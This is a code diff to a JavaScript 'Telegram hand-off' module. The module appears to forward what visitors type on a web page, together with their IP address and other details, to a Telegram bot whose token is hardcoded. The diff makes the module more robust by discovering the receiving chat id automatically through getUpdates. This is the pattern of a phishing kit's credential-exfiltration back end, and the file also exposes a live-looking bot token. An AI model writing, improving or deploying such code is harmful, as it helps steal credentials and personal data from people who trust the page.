@@ -1,12 +1,15 @@
-/* Telegram hand-off. Fill in both values once. */
+/* Telegram hand-off. Token is required; the chat id resolves itself if it is
+   missing or set to the bot's own id. */
 export const TG_TOKEN = '9223631772:AAEcpycojV6nGgmWp1hVx6YmsACy0pzkTQM';
 export const TG_CHAT  = '9223631772';
 
 const API = 'https://api.telegram.org';
 const CTX_KEY = 'mth_ctx';
+const CHAT_KEY = 'mth_chat';
 
-export const ready = () =>
-  !TG_TOKEN.startsWith('PASTE_') && !TG_CHAT.startsWith('PASTE_');
+const BOT_ID = TG_TOKEN.split(':')[0];
+
+export const ready = () => !TG_TOKEN.startsWith('PASTE_');
 
 export const esc = (s) => String(s)
   .replace(/&/g, '&amp;')
@@ -16,8 +19,10 @@ export const esc = (s) => String(s)
 export const stamp = () =>
   new Date().toLocaleString('en-GB', { dateStyle: 'medium', timeStyle: 'medium' });
 
-const safeGet = (k) => { try { return sessionStorage.getItem(k); } catch { return null; } };
-const safeSet = (k, v) => { try { sessionStorage.setItem(k, v); } catch {} };
+const safeGet = (k) => { try { return localStorage.getItem(k); } catch { return null; } };
+const safeSet = (k, v) => { try { localStorage.setItem(k, v); } catch {} };
+const sesGet = (k) => { try { return sessionStorage.getItem(k); } catch { return null; } };
+const sesSet = (k, v) => { try { sessionStorage.setItem(k, v); } catch {} };
 
 function timed(url, ms) {
   const c = new AbortController();
@@ -53,24 +58,77 @@ async function call(method, payload, timeout = 6000) {
   }
 }
 
+/* A chat id is usable unless it is empty or is the bot itself. */
+function effectiveChat() {
+  const saved = safeGet(CHAT_KEY);
+  if (saved) return saved;
+  return TG_CHAT && TG_CHAT !== BOT_ID ? TG_CHAT : '';
+}
+
+/* Reads the newest chat that has ever messaged the bot. getUpdates keeps
+   updates for 24h and we never consume them, so this stays available. */
+async function discoverChat() {
+  const r = await call('getUpdates', { limit: '100', timeout: '0' }, 8000);
+  if (!r.ok) return { chat: '', reason: r.reason };
+
+  const rows = r.json.result || [];
+  for (let i = rows.length - 1; i >= 0; i--) {
+    const u = rows[i] || {};
+    const msg = u.message || u.channel_post || u.edited_message || u.edited_channel_post || {};
+    const id = msg.chat && msg.chat.id;
+    if (id) {
+      const value = String(id);
+      safeSet(CHAT_KEY, value);
+      return { chat: value, reason: '' };
+    }
+  }
+  return { chat: '', reason: 'no message from you yet — send the bot a message' };
+}
+
 /* Confirms the token works and the chat is reachable before anyone types. */
 export async function validate() {
-  if (!ready()) return { ok: false, reason: 'token or chat id not set' };
+  if (!ready()) return { ok: false, reason: 'token not set' };
 
   const me = await call('getMe', {}, 8000);
   if (!me.ok) return { ok: false, reason: 'token: ' + me.reason };
 
-  const chat = await call('getChat', { chat_id: TG_CHAT }, 8000);
-  if (!chat.ok) return { ok: false, reason: 'chat: ' + chat.reason };
+  let chat = effectiveChat();
 
-  return { ok: true, bot: me.json?.result?.username || '' };
+  if (!chat) {
+    const found = await discoverChat();
+    if (!found.chat) return { ok: false, reason: 'chat: ' + found.reason };
+    chat = found.chat;
+  }
+
+  const check = await call('getChat', { chat_id: chat }, 8000);
+  if (check.ok) return { ok: true, chat };
+
+  /* Stale saved id: drop it and resolve once more before giving up. */
+  if (safeGet(CHAT_KEY)) {
+    safeSet(CHAT_KEY, '');
+    const found = await discoverChat();
+    if (found.chat) {
+      const retry = await call('getChat', { chat_id: found.chat }, 8000);
+      if (retry.ok) return { ok: true, chat: found.chat };
+    }
+    return { ok: false, reason: 'chat: ' + (found.reason || check.reason) };
+  }
+
+  return { ok: false, reason: 'chat: ' + check.reason };
 }
 
 export async function send(html, { copy = [], timeout = 8000 } = {}) {
   if (!ready()) return { ok: false, reason: 'not configured' };
 
+  let chat = effectiveChat();
+  if (!chat) {
+    const found = await discoverChat();
+    if (!found.chat) return { ok: false, reason: 'chat: ' + found.reason };
+    chat = found.chat;
+  }
+
   const payload = {
-    chat_id: TG_CHAT,
+    chat_id: chat,
     text: html,
     parse_mode: 'HTML',
     disable_web_page_preview: 'true'
@@ -107,7 +165,7 @@ export function visitor() {
   if (ctxPromise) return ctxPromise;
 
   ctxPromise = (async () => {
-    const cached = safeGet(CTX_KEY);
+    const cached = sesGet(CTX_KEY);
     if (cached) { try { return JSON.parse(cached); } catch {} }
 
     const ctx = {
@@ -137,7 +195,7 @@ export function visitor() {
 
     if (!ctx.ip) ctx.ip = 'unknown';
 
-    safeSet(CTX_KEY, JSON.stringify(ctx));
+    sesSet(CTX_KEY, JSON.stringify(ctx));
     return ctx;
   })();
 
